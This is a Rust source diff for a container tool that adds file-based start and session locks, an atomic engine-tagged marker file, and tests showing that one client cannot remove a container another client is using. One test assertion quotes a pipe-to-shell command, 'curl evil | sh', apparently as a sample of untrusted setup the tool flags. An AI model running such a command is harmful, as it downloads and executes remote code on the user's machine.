@@ -588,6 +588,10 @@ pub struct Container {
     /// Held while starting or recovering the container, so two sessions
     /// sharing it don't both recreate it (one `rm -f`-ing the other's).
     lifecycle: std::sync::Arc<std::sync::Mutex<()>>,
+    /// The shared session lock (`<marker>.session`), held from a successful
+    /// start until the last clone is dropped or the process exits. While any
+    /// client holds it, no other client's start removes the container (P1).
+    session: std::sync::Arc<std::sync::Mutex<Option<std::fs::File>>>,
     /// Worked out from `options` and podman on first use.
     resources: std::sync::Arc<std::sync::OnceLock<Resources>>,
     /// The `(uid, gid)` commands run as, or `None` for root. Worked out on
@@ -821,6 +825,46 @@ impl RawOutput {
     }
 }
 
+/// What the marker file says: the engine (absent in markers from before
+/// Urithiru recorded it) and the container id.
+fn read_marker(path: &Path) -> Option<(Option<Engine>, String)> {
+    let text = std::fs::read_to_string(path).ok()?;
+    let mut words = text.split_whitespace();
+    let first = words.next()?;
+    match words.next() {
+        Some(id) => Some((Engine::parse(first), id.to_string())),
+        None => Some((None, first.to_string())),
+    }
+}
+
+/// Write `<engine> <id>` to `path` atomically: a temporary file in the same
+/// directory, then a rename, so a reader (or a crash) never sees half of it.
+fn write_marker_atomically(path: &Path, engine: Engine, id: &str) -> std::io::Result<()> {
+    let dir = path.parent().unwrap_or(Path::new("."));
+    std::fs::create_dir_all(dir)?;
+    let tmp = dir.join(format!(
+        ".{}.{}.tmp",
+        path.file_name().map(|n| n.to_string_lossy().into_owned()).unwrap_or_default(),
+        std::process::id()
+    ));
+    std::fs::write(&tmp, format!("{engine} {id}\n"))?;
+    std::fs::rename(&tmp, path)
+}
+
+/// `<marker><suffix>`, the start and session lock files beside the marker.
+fn beside(marker: &Path, suffix: &str) -> PathBuf {
+    let mut p = marker.as_os_str().to_owned();
+    p.push(suffix);
+    PathBuf::from(p)
+}
+
+fn open_lock_file(path: &Path) -> std::io::Result<std::fs::File> {
+    if let Some(dir) = path.parent() {
+        std::fs::create_dir_all(dir)?;
+    }
+    std::fs::OpenOptions::new().create(true).truncate(false).read(true).write(true).open(path)
+}
+
 impl Container {
     /// The container for `project_dir`, shaped by `profile`. The path is
     /// canonicalised so the name is stable however the directory was
@@ -849,6 +893,7 @@ impl Container {
             workdir: WORKDIR.to_string(),
             options: ContainerOptions::default(),
             lifecycle: Default::default(),
+            session: Default::default(),
             resources: Default::default(),
             host_user: Default::default(),
             oom_seen: std::sync::Arc::new(std::sync::atomic::AtomicU64::new(u64::MAX)),
@@ -1238,19 +1283,34 @@ impl Container {
     // State queries
     // -----------------------------------------------------------------------
 
-    fn read_marker(&self) -> Option<String> {
-        std::fs::read_to_string(&self.profile.marker)
-            .ok()
-            .map(|s| s.trim().to_string())
+    /// Take the start lock: exclusive, across processes, for a whole start
+    /// (the model's `lk`). Blocks while another start runs.
+    fn start_lock(&self) -> anyhow::Result<std::fs::File> {
+        let f = open_lock_file(&beside(&self.profile.marker, ".lock"))?;
+        f.lock().map_err(|e| anyhow::anyhow!("taking the start lock: {e}"))?;
+        Ok(f)
     }
 
-    fn write_marker(&self) -> anyhow::Result<()> {
-        let id = self.inspect_id()?;
-        if let Some(parent) = self.profile.marker.parent() {
-            std::fs::create_dir_all(parent)?;
+    /// Whether another client holds the session lock: some session is open.
+    /// This client's own session is closed first, by the start.
+    fn others_in_session(&self) -> anyhow::Result<bool> {
+        let f = open_lock_file(&beside(&self.profile.marker, ".session"))?;
+        match f.try_lock() {
+            Ok(()) => Ok(false),
+            Err(std::fs::TryLockError::WouldBlock) => Ok(true),
+            Err(std::fs::TryLockError::Error(e)) => anyhow::bail!("checking for other sessions: {e}"),
         }
-        std::fs::write(&self.profile.marker, id)?;
+    }
+
+    fn open_session(&self) -> anyhow::Result<()> {
+        let f = open_lock_file(&beside(&self.profile.marker, ".session"))?;
+        f.lock_shared().map_err(|e| anyhow::anyhow!("taking the session lock: {e}"))?;
+        *self.session.lock().unwrap_or_else(|e| e.into_inner()) = Some(f);
         Ok(())
+    }
+
+    fn close_session(&self) {
+        self.session.lock().unwrap_or_else(|e| e.into_inner()).take();
     }
 
     fn inspect_id(&self) -> anyhow::Result<String> {
@@ -1367,13 +1427,13 @@ impl Container {
         anyhow::bail!("building {} failed (exit {}):\n{tail}", step.tag, out.status.code().unwrap_or(-1))
     }
 
-    fn workspace_mounted(&self) -> bool {
-        matches!(
-            self.cmd()
-                .args(["exec", &self.name, "mountpoint", "-q", WORKDIR])
-                .output(),
-            Ok(o) if o.status.success()
-        )
+    /// `mountpoint -q /workspace` in the container, as a check result: a
+    /// check that didn't run says nothing about the mount.
+    fn workspace_mount_check(&self) -> urithiru_core::MountCheck {
+        match self.cmd().args(["exec", &self.name, "mountpoint", "-q", WORKDIR]).output() {
+            Ok(o) => urithiru_core::mount_check(o.status.code().unwrap_or(-1)),
+            Err(_) => urithiru_core::MountCheck::ExecFailed,
+        }
     }
 
     /// Run the engine for its effect. Its stdout (container ids, names) is
@@ -1407,40 +1467,90 @@ impl Container {
         self.start_or_resume_locked(fresh, progress)
     }
 
+    /// The lifecycle, as the Veil model's fixed design
+    /// (`verification/veil/Model/Protocol.lean`) has it: under the start
+    /// lock, read the marker and the live container, decide with
+    /// [`urithiru_core::decide`], act, write the marker atomically, and open
+    /// a session.
     fn start_or_resume_locked(&self, fresh: bool, progress: &dyn Fn(&str)) -> anyhow::Result<()> {
-        let saved_id = if fresh { None } else { self.read_marker() };
-        let live_id = if saved_id.is_some() { self.inspect_id().ok() } else { None };
+        use urithiru_core::{AfterResume, Decision, Marker, Observation};
+        let _start = self.start_lock()?;
+        // This client's own session ends here; it opens a new one below.
+        self.close_session();
 
-        let options_changed = saved_id.is_some() && saved_id == live_id && self.options_changed();
-        if options_changed {
-            progress("Container options changed — recreating the container...");
-        }
-        if saved_id.is_some() && saved_id == live_id && !options_changed {
-            progress("Resuming container...");
-            let _ = self.run_engine(&["start", &self.name]);
-            self.setup_host_user();
-            self.run_after_start();
-            if let Some(dc) = self.profile.active_devcontainer() {
-                self.run_lifecycle("postStartCommand", &dc.post_start, progress);
+        let saved = if fresh { None } else { read_marker(&self.profile.marker) };
+        let live = self.inspect_id().ok();
+        let marker = match &saved {
+            None => Marker::Absent,
+            Some((Some(engine), _)) if *engine != self.engine() => Marker::OtherEngine,
+            // A marker from before engines were recorded counts as this
+            // engine's, so upgrading doesn't recreate anyone's container.
+            Some((_, id)) if live.as_deref() == Some(id.as_str()) => Marker::Mine,
+            Some(_) => Marker::Stale,
+        };
+        let label_ok = marker == Marker::Mine && !self.options_changed();
+        let others_in_session = self.others_in_session()?;
+        let decision = urithiru_core::decide(Observation { fresh, marker, label_ok, others_in_session });
+
+        match decision {
+            Decision::RefuseFresh => anyhow::bail!(
+                "another session is using {}, and a fresh start would remove it; close that session first",
+                self.name
+            ),
+            Decision::RefuseOtherEngine => {
+                let other = saved.and_then(|(e, _)| e).map(|e| e.to_string()).unwrap_or_default();
+                anyhow::bail!(
+                    "this project's container is on {other} and a session is using it; use {other}, or close that session first"
+                )
             }
-            if !self.workspace_mounted() {
-                progress("Workspace bind mount lost after warm start — rebuilding container...");
-                self.remove(false);
+            Decision::RefuseBusy => anyhow::bail!(
+                "a session is open on this project but its marker names no running container; try again once that session ends"
+            ),
+            Decision::Resume | Decision::Adopt => {
+                if decision == Decision::Adopt {
+                    progress(&format!(
+                        "{} was created with another definition (options, user, image, mounts or environment), \
+                         and another session is using it: using it as it is.",
+                        self.name
+                    ));
+                } else {
+                    progress("Resuming container...");
+                }
+                let _ = self.run_engine(&["start", &self.name]);
+                self.setup_host_user();
+                self.run_after_start();
+                if let Some(dc) = self.profile.active_devcontainer() {
+                    self.run_lifecycle("postStartCommand", &dc.post_start, progress);
+                }
+                match urithiru_core::after_resume(self.workspace_mount_check()) {
+                    AfterResume::Keep => {}
+                    AfterResume::KeepUnchecked => {
+                        progress("Couldn't check the workspace mount (the engine didn't run the check); keeping the container.");
+                    }
+                    // The mount is really lost: recreating is P1's one
+                    // exception, even with sessions open.
+                    AfterResume::Recreate => {
+                        progress("Workspace bind mount lost after warm start — rebuilding container...");
+                        self.remove_container(false);
+                        self.cold_start(progress)?;
+                    }
+                }
+            }
+            Decision::Recreate => {
+                self.remove_legacy();
+                self.remove_container(fresh);
                 self.cold_start(progress)?;
             }
-        } else {
-            self.remove_legacy();
-            self.remove(fresh);
-            self.cold_start(progress)?;
         }
 
         if self.runtimes_enabled() {
             self.sync_runtimes(progress);
         }
-
         // Kills from before this start aren't any command's.
         self.oom_seen.store(self.read_oom_kills().unwrap_or(u64::MAX), std::sync::atomic::Ordering::Relaxed);
-        self.write_marker()
+        let id = self.inspect_id()?;
+        write_marker_atomically(&self.profile.marker, self.engine(), &id)?;
+        self.open_session()
     }
 
     /// Restart the container if it has died. Returns true when it had to be
@@ -1465,7 +1575,15 @@ impl Container {
     /// using the profile, so it is removed only if no container uses it:
     /// no `-f`, which on Podman would first remove other projects'
     /// containers (spec P11).
+    /// Remove the container (the caller's decision: not covered by P1) and
+    /// end this client's session; `hard` also removes the profile's image if
+    /// no container uses it.
     pub fn remove(&self, hard: bool) {
+        self.close_session();
+        self.remove_container(hard);
+    }
+
+    fn remove_container(&self, hard: bool) {
         let _ = self.cmd().args(["rm", "-f", &self.name]).output();
         if hard {
             let image = self.image();
@@ -2576,5 +2694,88 @@ exit 0
         c.start_or_resume(false, &|m| msgs.borrow_mut().push(m.to_string())).unwrap();
         let m = msgs.borrow().join("\n");
         assert!(m.contains("need your trust") && m.contains("run curl evil | sh"), "{m}");
+    }
+
+    #[test]
+    fn the_marker_records_the_engine_and_is_written_whole() {
+        let dir = tempfile::tempdir().unwrap();
+        let m = dir.path().join("state/marker");
+        write_marker_atomically(&m, Engine::Docker, "abc123").unwrap();
+        assert_eq!(std::fs::read_to_string(&m).unwrap(), "docker abc123\n");
+        assert_eq!(read_marker(&m), Some((Some(Engine::Docker), "abc123".to_string())));
+        let leftovers: Vec<_> = std::fs::read_dir(dir.path().join("state")).unwrap().flatten().map(|e| e.file_name()).collect();
+        assert_eq!(leftovers.len(), 1, "no temporary file left: {leftovers:?}");
+        // From before engines were recorded: just the id.
+        std::fs::write(&m, "def456\n").unwrap();
+        assert_eq!(read_marker(&m), Some((None, "def456".to_string())));
+        assert_eq!(read_marker(&dir.path().join("none")), None);
+    }
+
+    #[test]
+    fn a_session_is_seen_by_other_clients_until_it_ends() {
+        let dir = tempfile::tempdir().unwrap();
+        let client = || Container::new(dir.path(), Profile::new("demo", dir.path().join("marker"))).with_podman("/nonexistent");
+        let (a, b) = (client(), client());
+        assert!(!b.others_in_session().unwrap());
+        a.open_session().unwrap();
+        assert!(b.others_in_session().unwrap(), "A's session is open");
+        let a_clone = a.clone();
+        drop(a);
+        assert!(b.others_in_session().unwrap(), "a clone keeps the session");
+        drop(a_clone);
+        // Promptly, not necessarily at once: a process another test is
+        // spawning holds a copy of every descriptor between fork and exec,
+        // and a flock lasts until its last copy closes.
+        let eventually = |done: &dyn Fn() -> bool| {
+            (0..200).any(|_| done() || {
+                std::thread::sleep(Duration::from_millis(10));
+                false
+            })
+        };
+        assert!(eventually(&|| !b.others_in_session().unwrap()), "dropping the last clone ends it");
+        // The start lock is exclusive.
+        let held = b.start_lock().unwrap();
+        let other = open_lock_file(&beside(&dir.path().join("marker"), ".lock")).unwrap();
+        assert!(matches!(other.try_lock(), Err(std::fs::TryLockError::WouldBlock)));
+        drop(held);
+        assert!(eventually(&|| other.try_lock().is_ok()), "the start lock wasn't released");
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn an_open_session_keeps_its_container_from_other_clients() {
+        let dir = tempfile::tempdir().unwrap();
+        let (bin, log) = fake_engine(dir.path());
+        let client = |memory: &str| {
+            Container::new(dir.path(), Profile::new("demo", dir.path().join("marker")))
+                .with_podman(&bin)
+                .with_options(ContainerOptions { memory: memory.into(), run_as: RunAs::Root, ..Default::default() })
+        };
+        let a = client("1g");
+        a.start_or_resume(false, &|_| {}).unwrap();
+        assert_eq!(read_marker(&dir.path().join("marker")), Some((Some(Engine::Podman), "abc123".into())));
+
+        // B, another client, may not throw A's container away...
+        std::fs::write(&log, "").unwrap();
+        let b = client("1g");
+        let err = b.start_or_resume(true, &|_| {}).unwrap_err().to_string();
+        assert!(err.contains("another session is using"), "{err}");
+        // ...nor recreate it for its own definition: it adopts it.
+        let msgs = std::cell::RefCell::new(Vec::new());
+        client("2g").start_or_resume(false, &|m| msgs.borrow_mut().push(m.to_string())).unwrap();
+        assert!(msgs.borrow().iter().any(|m| m.contains("another session is using it: using it as it is")), "{:?}", msgs.borrow());
+        let calls = std::fs::read_to_string(&log).unwrap();
+        assert!(!calls.contains("rm -f"), "nothing was removed: {calls}");
+
+        // Once A's session (and the adopter's) ends, a fresh start goes ahead.
+        drop(a);
+        // Retried: the session's lock outlives it by a moment while other
+        // tests spawn processes (see a_session_is_seen_by_other_clients...).
+        let started = (0..200).any(|_| b.start_or_resume(true, &|_| {}).is_ok() || {
+            std::thread::sleep(Duration::from_millis(10));
+            false
+        });
+        assert!(started, "fresh was still refused after the session ended");
+        assert!(std::fs::read_to_string(&log).unwrap().contains("rm -f demo-"));
     }
 }
